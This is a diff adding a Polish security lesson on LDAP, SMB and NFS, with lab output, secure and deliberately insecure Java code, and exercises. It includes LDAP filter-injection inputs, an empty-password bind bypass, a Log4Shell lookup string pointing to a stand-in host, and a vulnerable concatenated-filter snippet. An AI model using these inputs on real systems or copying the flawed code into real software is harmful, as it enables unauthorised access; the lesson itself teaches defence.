@@ -1,5 +1,1430 @@
 {
-  "theory": [],
-  "exercises": [],
-  "quiz": []
+  "theory": [
+    {
+      "type": "INTRO",
+      "heading": "Katalog firmy i dyski sieciowe",
+      "body": "Logowanie do aplikacji wewnętrznej „kontem firmowym” często oznacza LDAP (Active Directory, OpenLDAP, FreeIPA). Pliki wymiany z księgowością leżą na udziale SMB, a wolumeny starszych klastrów — na NFS. Te protokoły rzadko są pierwszym wyborem nowego projektu, ale backend developer spotyka je w integracjach, a atakujący w każdej sieci firmowej: LDAP to mapa organizacji, SMB to ruch boczny i ransomware (WannaCry przez SMBv1), NFS z AUTH_SYS ufa temu, co klient o sobie powie.\n\nW tej lekcji poznasz LDAP (DIT, DN, bind, wyszukiwanie, filtry, LDAPS i StartTLS), wstrzykiwanie filtrów LDAP i pułapkę pustego hasła, SMB (wersje, podpisywanie, szyfrowanie, dlaczego SMBv1 wyłączamy) i NFS (v3 kontra v4, AUTH_SYS, Kerberos, root_squash). Laboratorium uruchamia własny serwer LDAP z klientem JNDI w Javie i wysyła prawdziwe SMB2 NEGOTIATE do lokalnego serwera Windows.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "LDAP: drzewo, DN, bind i wyszukiwanie",
+      "body": "LDAP (RFC 4511, TCP 389, LDAPS 636) to protokół dostępu do katalogu — drzewa wpisów (DIT). Każdy wpis ma DN (Distinguished Name), np. uid=ola,ou=people,dc=atlas,dc=test, klasy obiektów i atrybuty (uid, cn, mail, memberOf). Operacje: Bind (uwierzytelnienie: anonimowe, simple z DN i hasłem, SASL — np. GSSAPI/Kerberos), Search (baza, zakres base/one/sub, filtr, lista atrybutów), Compare, Add, Modify, Delete, Unbind. Komunikaty kodowane są w ASN.1 BER.\n\nFiltry w notacji prefiksowej: (&(uid=ola)(objectClass=person)), (|(mail=*@atlas.test)(cn=Jan*)), (!(memberOf=cn=byli,…)), obecność (mail=*). W laboratorium klient JNDI zalogował się kontem usługowym svc-app i wyszukał (&(uid=ola)(objectClass=person)) → [ola].",
+      "code": null,
+      "image": "netsec/ns08-06-1.svg",
+      "imageAlt": "Katalog LDAP. Drzewo: dc=atlas,dc=test: ou=people: uid=ola. Operacje: Bind: Search (baza, zakres, filtr): Modify, Unbind. Porty: 389 + StartTLS: 636 LDAPS: BER na drucie. Laboratorium: JNDI z JDK przeciw serwerowi LDAPv3."
+    },
+    {
+      "type": "ANALOGY",
+      "heading": "Książka telefoniczna z recepcją",
+      "body": "Katalog LDAP to firmowa książka telefoniczna z hierarchią: firma → dział → osoba. Bind to pokazanie przepustki recepcji (anonimowo, przepustką z hasłem albo legitymacją Kerberos). Search to prośba „podaj mi wszystkie osoby z działu finansów, które mają telefon” — recepcja odpowiada wpisami. Wstrzyknięcie filtru to sytuacja, gdy w miejsce nazwiska wpisujesz gwiazdkę, a recepcjonista bez zastanowienia czyta Ci całą książkę.",
+      "code": null
+    },
+    {
+      "type": "VISUAL_EXAMPLE",
+      "heading": "Simple bind na drucie i przez TLS",
+      "body": "Laboratorium nagrało ruch klienta JNDI przez proxy:\n\nldap:// — 1851 B; w bajtach widać DN uid=svc-app,ou=people,dc=atlas,dc=test i hasło konta usługowego oraz hasło użytkownika ola przy logowaniu — simple bind przesyła hasło jawnym tekstem (jako OCTET STRING w BER).\nldaps:// — 13121 B; ani DN, ani hasło nie są widoczne. Wyniki wyszukiwań identyczne.\n\nLog serwera (bez haseł): bind uid=svc-app,ou=people,dc=atlas,dc=test password | search 1 | search 4 | search 0 | search 1 | bind uid=ola,ou=people,dc=atlas,dc=test password | bind uid=ola,ou=people,dc=atlas,dc=test password | bind uid=ola,ou=people,dc=atlas,dc=test empty.\n\nStartTLS (rozszerzona operacja na 389) daje ten sam efekt co LDAPS, ale — jak w SMTP — klient musi go wymagać, inaczej atakujący może go usunąć. Active Directory od 2020 r. promuje LDAP signing i channel binding; simple bind bez TLS powinien być zablokowany po stronie serwera.",
+      "code": null,
+      "image": "netsec/ns08-06-2.svg",
+      "imageAlt": "Simple bind. ldap://: DN i hasło jawnie: filtry i atrybuty: ~1,9 KB. ldaps://: tylko TLS: te same wyniki: ~13 KB. StartTLS: na 389: klient musi wymagać: jak w SMTP. Bez TLS każde logowanie ujawnia hasło."
+    },
+    {
+      "type": "CODE_BASIC",
+      "heading": "Uwierzytelnianie LDAP w Spring Security",
+      "body": "Spring Security LDAP: bind użytkownika jego DN-em i hasłem przez LDAPS, wyszukiwanie z parametrami (bez sklejania filtrów), mapowanie grup na role.",
+      "code": "@Bean\nDefaultSpringSecurityContextSource contextSource() {\n  var cs = new DefaultSpringSecurityContextSource(\"ldaps://ldap.atlas.test:636/dc=atlas,dc=test\");\n  cs.setUserDn(\"uid=svc-app,ou=people,dc=atlas,dc=test\");\n  cs.setPassword(System.getenv(\"LDAP_BIND_PASSWORD\"));          // z menedżera sekretów\n  return cs;\n}\n\n@Bean\nAuthenticationManager ldapAuth(BaseLdapPathContextSource cs) {\n  var f = new LdapBindAuthenticationManagerFactory(cs);\n  f.setUserSearchBase(\"ou=people\");\n  f.setUserSearchFilter(\"(&(uid={0})(objectClass=person))\");    // {0} — escapowane\n  f.setLdapAuthoritiesPopulator(groups(cs));\n  return f.createAuthenticationManager();\n}\n// BindAuthenticator odrzuca puste hasło (BadCredentialsException) — nie wyłączaj tego"
+    },
+    {
+      "type": "CODE_PRACTICAL",
+      "heading": "Laboratorium: LDAP z JNDI, SMB2 NEGOTIATE, AUTH_SYS",
+      "body": "Skrypt Pythona: serwer LDAPv3 w BER (Bind, Search z filtrami &, |, !, =, *, podciągi), rejestrujący proxy, wariant LDAPS; program Javy (JNDI z JDK) robi wyszukiwania i logowania. SMB: pakiet SMB2 NEGOTIATE do 127.0.0.1:445 i próba SMBv1. NFS: zbudowanie poświadczenia RPC AUTH_SYS.",
+      "code": "python -I scripts/content-migration/netsec/lessons/ns08_06_directory_lab.py\n\nwyszukanie uid=ola:          [ola]\nwejście „*” sklejone w filtr: [ola, jan, ewa, svc-app]\nwejście „*” jako {0}:         []\nwejście „e*”:                 [ewa]\nlogowanie dobrym hasłem: OK, złym: FAIL, PUSTYM: OK\nldap://: hasło widoczne; ldaps://: niewidoczne (13121 B)\nSMB: dialekt 3.1.1, podpisywanie wymagane: tak, szyfr AES-256-GCM; przy ofercie tylko 2.0.2 → 2.0.2; próba SMBv1: connection reset (SMBv1 wyłączony)\nNFS AUTH_SYS (uid 0): 00000001000000206b0a50c40000000a6c6170746f702d6f6c610000000000000000000000000000\n  root_squash: uid 0 → 65534:65534\nRESULT: OK"
+    },
+    {
+      "type": "STEP_BY_STEP",
+      "heading": "Bezpieczna integracja z katalogiem LDAP",
+      "body": "1. Tylko LDAPS (636) lub StartTLS wymagany po stronie klienta; weryfikacja certyfikatu i nazwy serwera.\n2. Konto usługowe tylko do odczytu potrzebnych atrybutów, hasło lub certyfikat z menedżera sekretów; najlepiej uwierzytelnianie przez Kerberos/SASL lub OIDC zamiast własnego LDAP.\n3. Logowanie użytkownika: znajdź DN wyszukaniem z parametrem {0}, potem bind tym DN-em i hasłem — odrzuć puste hasło przed bindem.\n4. Filtry wyłącznie z parametrami (JNDI search(filterExpr, args), Spring LdapQueryBuilder, LdapEncoder.filterEncode) — nigdy sklejanie.\n5. Limity: sizeLimit, timeLimit, paginacja (Paged Results) — chroni przed wyciąganiem całego katalogu.\n6. Grupy → role mapowane jawnie; zagnieżdżone grupy AD (LDAP_MATCHING_RULE_IN_CHAIN) z rozwagą.\n7. Po stronie serwera: wyłączony anonimowy odczyt, zakaz unauthenticated bind, LDAP signing i channel binding w AD.\n8. Monitoring: duża liczba wyszukiwań lub nietypowe filtry z konta usługowego — sygnał rozpoznania (BloodHound, ldapdomaindump).",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Wstrzyknięcie filtru i pułapka pustego hasła",
+      "body": "Kod sklejający filtr „(&(uid=” + wejście + „)(objectClass=person))” pozwala użytkownikowi zmienić logikę zapytania. W laboratorium wejście „*” zamieniło warunek równości na obecność i zwróciło wszystkich: [ola, jan, ewa, svc-app]; „e*” — wszystkich z uid na „e”: [ewa]. Bardziej złożone wejścia, np. „*)(memberOf=cn=admins*”, pozwalają zgadywać atrybuty znak po znaku (blind LDAP injection). Ta sama gwiazdka przekazana jako argument {0} została zakodowana (\\2a) i nie zwróciła nikogo: [].\n\nUnauthenticated bind (RFC 4513 §5.1.2): simple bind z DN i pustym hasłem to w rozumieniu protokołu bind anonimowy — wiele serwerów odpowiada sukcesem. Aplikacja, która sprawdza hasło przez „bind się udał”, wpuszcza każdego, kto poda login i puste hasło. W laboratorium logowanie jako ola z pustym hasłem: OK. Ochrona: odrzucenie pustego hasła w aplikacji (Spring BindAuthenticator robi to domyślnie) i wyłączenie unauthenticated bind na serwerze.",
+      "code": null,
+      "image": "netsec/ns08-06-3.svg",
+      "imageAlt": "Dwa błędy integracji. Wstrzyknięcie: \"(uid=\" + q + \")\": q = * → wszyscy: {0} → \\2a → nikt. Pusty bind: DN + \"\": = anonimowy: sukces. Ochrona: parametry, limity: odrzuć puste hasło: serwer: zakaz. Laboratorium: 4 wpisy dla „*”, logowanie pustym hasłem OK."
+    },
+    {
+      "type": "USAGE",
+      "heading": "SMB i NFS",
+      "body": "SMB (TCP 445; dawniej NetBIOS 137–139) to udziały plików i drukarek Windows, a także transport dla RPC (zdalne zarządzanie, DCSync). SMBv1 (1984/CIFS) — bez współczesnej integralności, podatny na EternalBlue (MS17-010, WannaCry, NotPetya) — wyłączony domyślnie od Windows 10 1709. SMB 2.x (2006) uprościł protokół; SMB 3.x dodał szyfrowanie (AES-CCM/GCM), SMB 3.1.1 — integralność negocjacji (pre-auth integrity SHA-512) i AES-256-GCM. W laboratorium lokalny serwer Windows: dialekt 3.1.1, podpisywanie wymagane: tak, szyfr AES-256-GCM; przy ofercie tylko 2.0.2 → 2.0.2; próba SMBv1: connection reset (SMBv1 wyłączony).\n\nNFS (TCP 2049): v3 bezstanowy, z pomocniczymi usługami (portmapper 111, mountd) i AUTH_SYS — klient sam wpisuje uid/gid do poświadczenia RPC (w laboratorium: 48 B dla uid 1001), serwer mu wierzy; uprawnienia zależą więc od tego, kto kontroluje maszynę klienta. root_squash zamienia uid 0 na nobody (65534:65534), no_root_squash zostawia root (0:0). NFSv4 to jeden port, stan, ACL, identyfikatory tekstowe i Kerberos (sec=krb5, krb5i — integralność, krb5p — szyfrowanie). W chmurze: EFS (NFSv4.1 z TLS), Azure Files (SMB 3 / NFS 4.1).",
+      "code": null,
+      "image": "netsec/ns08-06-4.svg",
+      "imageAlt": "SMB i NFS. SMB 445: v1 wyłączony: 3.1.1 + AES-GCM: podpisywanie. NFS 2049: v3 + AUTH_SYS: klient podaje uid: root_squash. NFSv4: jeden port, stan: sec=krb5p: EFS z TLS. Laboratorium: lokalny Windows wynegocjował SMB 3.1.1, SMBv1 odrzucony."
+    },
+    {
+      "type": "PITFALL",
+      "heading": "Katalogi i udziały jako autostrada ataku",
+      "body": "LDAP bez TLS ujawnia hasła przy każdym logowaniu; anonimowy odczyt katalogu daje atakującemu listę kont, grup i administratorów. Konto usługowe aplikacji z prawem zapisu w katalogu albo z hasłem w application.properties w repozytorium to klucz do całej domeny. Wstrzyknięcie filtrów i pusty bind to klasyczne błędy własnych integracji.\n\nSMB: port 445 wystawiony do Internetu (skanowany nieustannie), SMBv1 włączony dla starej drukarki, brak wymogu podpisywania (ataki NTLM relay), udziały „Everyone: Full Control” z danymi osobowymi, ransomware szyfrujący zamapowane dyski. NFS: eksport do całej podsieci z no_root_squash (root na dowolnym laptopie = root na plikach), AUTH_SYS w sieci, w której użytkownicy mają własne maszyny, NFSv3 bez szyfrowania przez niezaufaną sieć.",
+      "code": null
+    },
+    {
+      "type": "NOTE",
+      "heading": "Gdzie spotkasz je jako backend developer",
+      "body": "LDAP: logowanie firmowe w aplikacjach wewnętrznych (dziś lepiej przez OIDC/SAML z IdP, który sam rozmawia z AD), synchronizacja użytkowników i grup, książka adresowa, Kerberos/SPNEGO w aplikacjach Windows. JNDI ma też ciemną kartę: Log4Shell (CVE-2021-44228) używał lookupów ${jndi:ldap://…} do ładowania zdalnego kodu — od JDK 8u191 zdalne ładowanie klas przez LDAP jest domyślnie wyłączone (com.sun.jndi.ldap.object.trustURLCodebase=false).\n\nSMB: pliki wymiany z systemami Windows (księgowość, skanery), czasem przez bibliotekę smbj (SMB2/3) — nigdy przez jcifs w starej wersji (tylko SMBv1). NFS: wolumeny trwałe w Kubernetes (PersistentVolume nfs, EFS CSI), współdzielone katalogi starszych aplikacji; pamiętaj o uid/gid kontenera (runAsUser) zgodnym z uprawnieniami na eksporcie i o locking/fsync przy wielu zapisujących.",
+      "code": null
+    },
+    {
+      "type": "CODE_WRONG",
+      "heading": "LDAP sklejany i logowanie przez „bind się udał”",
+      "body": "Filtr sklejony z wejścia, brak sprawdzenia pustego hasła, ldap:// bez TLS i stary klient SMBv1.",
+      "code": "env.put(Context.PROVIDER_URL, \"ldap://dc1.atlas.test:389\");          // hasła jawnie\n\nString filter = \"(&(uid=\" + login + \")(objectClass=person))\";      // wstrzyknięcie\nvar r = ctx.search(\"ou=people,dc=atlas,dc=test\", filter, sc);\n\nboolean authenticate(String dn, String password) {\n  try { new InitialDirContext(env(dn, password)).close(); return true; }  // pusty password = sukces\n  catch (NamingException e) { return false; }\n}\n\n// jcifs 1.x — tylko SMBv1\nSmbFile f = new SmbFile(\"smb://fs01/wymiana/raport.csv\", auth);\n\n# /etc/exports\n/srv/dane 10.0.0.0/8(rw,no_root_squash)"
+    },
+    {
+      "type": "CODE_RIGHT",
+      "heading": "LDAPS, parametry, odrzucenie pustego hasła, SMB 3",
+      "body": "Parametryzowane filtry, LDAPS, walidacja hasła przed bindem, smbj z SMB 3 i szyfrowaniem, eksport NFS z Kerberosem.",
+      "code": "env.put(Context.PROVIDER_URL, \"ldaps://dc1.atlas.test:636\");\nvar r = ctx.search(\"ou=people,dc=atlas,dc=test\", \"(&(uid={0})(objectClass=person))\", new Object[]{login}, sc);\n\nboolean authenticate(String dn, String password) {\n  if (password == null || password.isBlank()) return false;          // zanim bind\n  try { new InitialDirContext(env(dn, password)).close(); return true; }\n  catch (AuthenticationException e) { return false; }\n}\n\n// smbj — SMB 2/3 z szyfrowaniem\nvar cfg = SmbConfig.builder().withEncryptData(true).withSigningRequired(true).build();\ntry (var client = new SMBClient(cfg); var conn = client.connect(\"fs01.atlas.test\")) { /* ... */ }\n\n# /etc/exports (NFSv4 + Kerberos z szyfrowaniem)\n/srv/dane 10.1.20.0/24(rw,sec=krb5p,root_squash)"
+    },
+    {
+      "type": "SUMMARY",
+      "heading": "Najważniejsze fakty",
+      "body": "LDAP: 389 (StartTLS) / 636 (LDAPS); DIT, DN, atrybuty; Bind (anonimowy, simple, SASL), Search (baza, zakres, filtr). Simple bind bez TLS = hasło jawnie. Filtry tylko z parametrami ({0}, LdapEncoder); puste hasło odrzucaj przed bindem (unauthenticated bind). SMB: 445; SMBv1 wyłączony (EternalBlue); SMB 3.1.1 z pre-auth integrity, podpisywaniem i AES-GCM; nie wystawiać 445 do Internetu. NFS: 2049; v3 + AUTH_SYS ufa klientowi; root_squash; NFSv4 z sec=krb5p.\n\nŹródła:\nRFC 4511 LDAP: The Protocol — https://www.rfc-editor.org/rfc/rfc4511.html\nRFC 4513 LDAP Authentication Methods — https://www.rfc-editor.org/rfc/rfc4513.html\nRFC 4515 LDAP String Representation of Search Filters — https://www.rfc-editor.org/rfc/rfc4515.html\nOWASP LDAP Injection Prevention Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/LDAP_Injection_Prevention_Cheat_Sheet.html\nMS-SMB2 — https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-smb2/\nMicrosoft: Stop using SMB1 — https://techcommunity.microsoft.com/blog/filecab/stop-using-smb1/425858\nRFC 7530 NFSv4 — https://www.rfc-editor.org/rfc/rfc7530.html\nSpring Security LDAP — https://docs.spring.io/spring-security/reference/servlet/authentication/passwords/ldap.html",
+      "code": null
+    }
+  ],
+  "exercises": [
+    {
+      "prompt": "Hasła w ruchu LDAP — przygotuj analizę i test poprawki.\nAnaliza ruchu z serwera aplikacji pokazuje DN i hasła użytkowników.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: hasło widoczne.",
+      "solution": "Wniosek: Simple bind przez ldap:// bez TLS.\nSprawdzenie: Przechwycić port 389.\nOdbiór: LDAPS lub wymagany StartTLS, rotacja haseł konta usługowego.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Lista wszystkich użytkowników — przygotuj analizę i test poprawki.\nWyszukiwarka pracowników zwraca cały katalog po wpisaniu „*”.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: 4 wpisy.",
+      "solution": "Wniosek: Filtr sklejony z wejścia.\nSprawdzenie: Przetestować wejścia *, )(, \\.\nOdbiór: Parametry {0} lub LdapEncoder.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Logowanie pustym hasłem — przygotuj analizę i test poprawki.\nPentester loguje się do panelu jako dowolny użytkownik z pustym hasłem.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: OK z pustym.",
+      "solution": "Wniosek: Unauthenticated bind traktowany jako sukces.\nSprawdzenie: Test logowania z pustym hasłem.\nOdbiór: Odrzucenie pustego hasła i wyłączenie na serwerze.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Hasło konta usługowego w repozytorium — przygotuj analizę i test poprawki.\nW application.properties jest hasło konta svc-app z prawem zapisu w AD.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Najmniejsze uprawnienia.",
+      "solution": "Wniosek: Sekret w kodzie i nadmiarowe uprawnienia.\nSprawdzenie: Skan sekretów i uprawnienia konta.\nOdbiór: Menedżer sekretów, konto tylko do odczytu, rotacja.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Anonimowy odczyt katalogu — przygotuj analizę i test poprawki.\nZ dowolnego hosta można pobrać listę kont i grup bez logowania.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Rozpoznanie.",
+      "solution": "Wniosek: Włączony anonimowy odczyt.\nSprawdzenie: ldapsearch -x bez bind.\nOdbiór: Wyłączenie anonimowego dostępu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Rozpoznanie BloodHound — przygotuj analizę i test poprawki.\nSIEM: konto użytkownika wykonało tysiące zapytań LDAP w kilka minut.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Detekcja.",
+      "solution": "Wniosek: Narzędzie rozpoznania AD (SharpHound).\nSprawdzenie: Profil zapytań konta.\nOdbiór: Alert na wolumen i typy filtrów, ograniczenie uprawnień odczytu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Log4Shell — przygotuj analizę i test poprawki.\nLogi zawierają ${jndi:ldap://zly.example/a}.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. JNDI lookup.",
+      "solution": "Wniosek: Próba wykorzystania CVE-2021-44228.\nSprawdzenie: Wersje log4j i ruch wychodzący LDAP.\nOdbiór: Aktualizacja log4j, blokada wychodzącego LDAP.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "SMBv1 dla drukarki — przygotuj analizę i test poprawki.\nNa serwerze plików włączono SMBv1, bo stara drukarka skanuje do udziału.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: SMBv1 odrzucony.",
+      "solution": "Wniosek: Wektor EternalBlue i brak integralności.\nSprawdzenie: Get-SmbServerConfiguration.\nOdbiór: Wymiana urządzenia lub skan do SFTP/e-mail; SMBv1 wyłączony.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "445 w Internecie — przygotuj analizę i test poprawki.\nSkan zewnętrzny pokazuje otwarty port 445 serwera plików.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Nigdy publicznie.",
+      "solution": "Wniosek: Udział SMB wystawiony publicznie.\nSprawdzenie: Reguły zapory i NAT.\nOdbiór: Zamknięcie, dostęp przez VPN.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "NTLM relay — przygotuj analizę i test poprawki.\nAtakujący przekazuje uwierzytelnienie NTLM do serwera plików.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: signing required.",
+      "solution": "Wniosek: Brak wymogu podpisywania SMB.\nSprawdzenie: Sprawdzić RequireSecuritySignature.\nOdbiór: Wymóg podpisywania, wyłączenie NTLM tam, gdzie się da.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Ransomware na dyskach sieciowych — przygotuj analizę i test poprawki.\nZaszyfrowane pliki na wszystkich zamapowanych udziałach.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Odporność.",
+      "solution": "Wniosek: Szerokie uprawnienia zapisu i zamapowane dyski.\nSprawdzenie: Uprawnienia udziałów.\nOdbiór: Najmniejsze uprawnienia, kopie niezmienialne, segmentacja.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "no_root_squash — przygotuj analizę i test poprawki.\nUżytkownik z własnym laptopem w podsieci odczytał pliki innych przez NFS.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Laboratorium: AUTH_SYS.",
+      "solution": "Wniosek: AUTH_SYS ufa uid klienta, root nie jest mapowany.\nSprawdzenie: Sprawdzić /etc/exports.\nOdbiór: root_squash, ograniczenie klientów, NFSv4 z krb5.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "NFS bez szyfrowania między centrami danych — przygotuj analizę i test poprawki.\nWolumen NFS montowany przez łącze między lokalizacjami.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Poufność.",
+      "solution": "Wniosek: NFS bez szyfrowania na niezaufanej ścieżce.\nSprawdzenie: Przechwycić port 2049.\nOdbiór: sec=krb5p lub tunel (WireGuard/IPsec).\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Kontener bez dostępu do NFS — przygotuj analizę i test poprawki.\nPod nie może pisać do wolumenu NFS: Permission denied.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. uid/gid.",
+      "solution": "Wniosek: uid kontenera nie zgadza się z właścicielem na eksporcie.\nSprawdzenie: id w kontenerze i ls -n na serwerze.\nOdbiór: runAsUser/fsGroup zgodne z eksportem.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "StartTLS opcjonalny — przygotuj analizę i test poprawki.\nKlient LDAP z StartTLS w trybie „jeśli się da” łączył się jawnie w jednej sieci.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Jak w SMTP.",
+      "solution": "Wniosek: Usunięcie StartTLS przez pośrednika.\nSprawdzenie: Konfiguracja klienta.\nOdbiór: Wymóg StartTLS lub LDAPS.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Certyfikat LDAPS niezweryfikowany — przygotuj analizę i test poprawki.\nKod używa TrustManagera akceptującego wszystko dla LDAPS.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lekcja 07/07.",
+      "solution": "Wniosek: Brak weryfikacji — MITM przechwyci hasła.\nSprawdzenie: Przegląd kodu SSLContext.\nOdbiór: Truststore z CA katalogu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Wynik bez limitu — przygotuj analizę i test poprawki.\nEndpoint wyszukiwania osób zwraca 80 000 wpisów i zabija pamięć.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Limity.",
+      "solution": "Wniosek: Brak sizeLimit i paginacji.\nSprawdzenie: Sprawdzić SearchControls.\nOdbiór: setCountLimit, Paged Results.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Byli pracownicy wciąż mają dostęp — przygotuj analizę i test poprawki.\nAplikacja z lokalną kopią użytkowników LDAP nie wie o wyłączonych kontach.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Cykl życia.",
+      "solution": "Wniosek: Synchronizacja bez stanu konta.\nSprawdzenie: Sprawdzić userAccountControl/nsAccountLock.\nOdbiór: Uwierzytelnianie bind przy każdym logowaniu lub OIDC.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "jcifs w zależnościach — przygotuj analizę i test poprawki.\nSkaner SCA wskazuje jcifs 1.3.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Klient SMB 2/3.",
+      "solution": "Wniosek: Biblioteka tylko z SMBv1.\nSprawdzenie: Drzewo zależności.\nOdbiór: smbj lub jcifs-ng.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "LDAP signing w AD — przygotuj analizę i test poprawki.\nMicrosoft ostrzega o simple bindach bez podpisu (zdarzenie 2889).",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Utwardzanie AD.",
+      "solution": "Wniosek: Klienci używają niepodpisanego LDAP.\nSprawdzenie: Zdarzenia 2887/2889 na DC.\nOdbiór: LDAPS lub SASL z podpisywaniem, channel binding.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Kod: ctx.search(base, \"(&(uid=\" + q + \")(objectClass=person))\", sc). Laboratorium dla q = \"ola\" → [ola], q = \"*\" → [ola, jan, ewa, svc-app], q = \"e*\" → [ewa]. Wyjaśnij i popraw.",
+      "hint": "Gwiazdka zmienia równość w obecność/podciąg.",
+      "solution": "Wejście staje się częścią składni filtru: „*” to test obecności, „e*” to podciąg. Poprawka: search(base, \"(&(uid={0})(objectClass=person))\", new Object[]{q}, sc) — JNDI koduje * jako \\2a; wynik: []. Plus limity wyników."
+    },
+    {
+      "prompt": "Logowanie w aplikacji: bind DN-em użytkownika i podanym hasłem; sukces = zalogowany. Laboratorium: dobre hasło OK, złe FAIL, puste OK. Co się dzieje i jak naprawić po obu stronach?",
+      "hint": "RFC 4513 §5.1.2.",
+      "solution": "DN + puste hasło to „unauthenticated bind” — wg protokołu bind anonimowy, serwer zwraca sukces. Aplikacja: odrzucić null/puste hasło przed bindem (Spring BindAuthenticator robi to), łapać AuthenticationException. Serwer: wyłączyć unauthenticated bind (OpenLDAP: domyślnie odrzuca; AD: dsHeuristics), wyłączyć anonimowy odczyt."
+    },
+    {
+      "prompt": "Porównaj przechwycenia: ldap:// (1851 B) i ldaps:// (13121 B) z tymi samymi operacjami. Co widać w pierwszym i skąd różnica rozmiaru?",
+      "hint": "BER, TLS.",
+      "solution": "ldap://: DN konta usługowego i użytkownika, hasła (OCTET STRING w BindRequest), filtry i zwrócone atrybuty (mail, memberOf). ldaps://: tylko rekordy TLS; więcej bajtów przez handshake TLS przy każdym nowym połączeniu (JNDI otwierał kilka połączeń — po jednym na logowanie)."
+    },
+    {
+      "prompt": "SMB2 NEGOTIATE z laboratorium: dialekt 3.1.1, podpisywanie wymagane: tak, szyfr AES-256-GCM; przy ofercie tylko 2.0.2 → 2.0.2; próba SMBv1: connection reset (SMBv1 wyłączony). Co to mówi o konfiguracji serwera i co sprawdzić na serwerze plików firmy?",
+      "hint": "Dialekt, podpisywanie, SMBv1.",
+      "solution": "Serwer wybiera najwyższy wspólny dialekt (3.1.1 z AES-256-GCM, gdy klient go oferuje), ale przyjmuje też 2.0.2 od starego klienta — bez szyfrowania. Podpisywanie wymagane chroni przed NTLM relay. SMBv1 odrzucony. Na serwerze firmy: Get-SmbServerConfiguration (EnableSMB1Protocol=False, RequireSecuritySignature=True, EncryptData dla wrażliwych udziałów, RejectUnencryptedAccess)."
+    },
+    {
+      "prompt": "Poświadczenie NFS AUTH_SYS z laboratorium dla uid 0: 00000001000000206b0a50c40000000a6c6170746f702d6f6c610000000000000000000000000000. Rozpisz pola i oceń, co może zrobić użytkownik z rootem na własnym laptopie w podsieci eksportu z no_root_squash.",
+      "hint": "flavor, length, stamp, machinename, uid, gid, gids.",
+      "solution": "00000001 — flavor AUTH_SYS; 00000020 — długość 32 B; znacznik czasu; 0000000a + „laptop-ola” (wyrównane) — nazwa maszyny; 00000000 uid 0; 00000000 gid 0; 00000000 — 0 grup. Serwer wierzy tym liczbom: z no_root_squash root laptopa = root na eksporcie (odczyt i zapis wszystkiego); z root_squash dostaje 65534:65534, ale nadal może podać dowolny inny uid (np. 1001) i czytać cudze pliki. Rozwiązanie: NFSv4 z Kerberosem."
+    },
+    {
+      "prompt": "Zaprojektuj logowanie firmowe do nowej aplikacji Spring Boot w firmie z Active Directory. Porównaj: (a) Spring Security LDAP bind do AD, (b) OIDC przez Entra ID/ADFS/Keycloak federowany z AD.",
+      "hint": "Hasło w aplikacji, MFA, SSO.",
